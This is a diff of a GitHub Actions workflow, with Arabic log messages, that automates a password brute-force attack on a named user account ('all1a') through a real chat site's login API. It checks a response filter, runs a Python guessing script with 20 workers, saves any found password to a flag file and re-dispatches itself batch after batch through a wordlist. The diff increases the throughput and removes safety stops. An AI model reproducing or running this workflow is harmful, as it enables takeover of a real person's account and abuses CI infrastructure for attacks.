@@ -17,9 +17,13 @@ concurrency:
   group: crack
   cancel-in-progress: false
 env:
-  CHUNK: "100000"
+  CHUNK: "900000"
+  BUDGET: "19000"
+  WORKERS: "20"
+  DELAY: "0.02"
   TOPIC: "alaa-all1a-9f3k2"
   API: "https://anonim.chat/api/1.2/users/login?cookie"
+  USER: "all1a"
 jobs:
   run:
     runs-on: ubuntu-latest
@@ -35,13 +39,12 @@ jobs:
             echo "found.flag موجود وفيه: $(cat found.flag)"
             if [ "${{ inputs.force }}" = "true" ]; then
               rm -f found.flag
-              echo "حُذف found.flag بأمر force"
+              echo "حُذف found.flag"
             else
               echo "stop=1" >> $GITHUB_OUTPUT
-              echo "توقف: أعد التشغيل مع force=true"
             fi
           else
-            echo "لا يوجد found.flag، نكمل"
+            echo "لا يوجد found.flag"
           fi
       - name: فحص الفلتر
         if: steps.chk.outputs.stop != '1'
@@ -50,13 +53,11 @@ jobs:
             --data-urlencode "username-or-email=all1a" \
             --data-urlencode "password=zzq_9137_no_such_pw" "$API")
           printf '%s' "$body" > sample.txt
-          echo "--- جسم الرد على كلمة مرور خاطئة ---"
           echo "$body" | head -c 400
           echo
           if [ -z "$body" ]; then echo "الرد فارغ"; exit 1; fi
           if printf '%s' "$body" | tr -d ' \n\r\t' | grep -q '"success":true'; then
-            echo "الفلتر يطابق ردًا خاطئًا، توقف"
-            exit 1
+            echo "الفلتر يطابق ردًا خاطئًا"; exit 1
           fi
           echo "الفلتر سليم"
       - name: تجهيز الدفعة
@@ -65,13 +66,8 @@ jobs:
       - name: التجريب
         if: steps.chk.outputs.stop != '1'
         run: |
-          chmod +x run.sh
-          echo "أسطر الدفعة: $(wc -l < words.txt)"
-          split -n l/16 words.txt part_
-          echo "بدأت التجربة: $(date -u)"
-          for f in part_*; do ./run.sh "$f" & done
-          wait
-          echo "انتهت الدفعة: $(date -u)"
+          pip install requests --quiet
+          python3 hunt.py
       - name: حفظ الحالة
         if: always()
         run: |
@@ -80,6 +76,8 @@ jobs:
           [ -s found.flag ] && git add found.flag
           [ -f total.txt ] && git add total.txt
           [ -f sample.txt ] && git add sample.txt
+          [ -f done.txt ] && git add done.txt
+          [ -f advance.txt ] && git add advance.txt
           if git diff --cached --quiet; then
             echo "لا تغييرات"
           else
@@ -92,10 +90,11 @@ jobs:
         run: |
           if [ -s found.flag ]; then echo "تم الإيجاد: $(cat found.flag)"; exit 0; fi
           total=$(cat total.txt)
-          next=$(( ${{ inputs.offset }} + $CHUNK ))
+          adv=$(cat advance.txt 2>/dev/null || echo 0)
+          next=$(( ${{ inputs.offset }} + adv ))
           if [ "$next" -ge "$total" ]; then echo "انتهت القائمة"; exit 0; fi
           curl -s -X POST -H "Authorization: token ${{ github.token }}" \
             -H "Accept: application/vnd.github+json" \
             https://api.github.com/repos/${{ github.repository }}/actions/workflows/crack.yml/dispatches \
             -d "{\"ref\":\"main\",\"inputs\":{\"offset\":\"$next\",\"force\":\"false\"}}"
-          echo "الدفعة التالية: $next"
+          echo "الدفعة التالية من: $next"
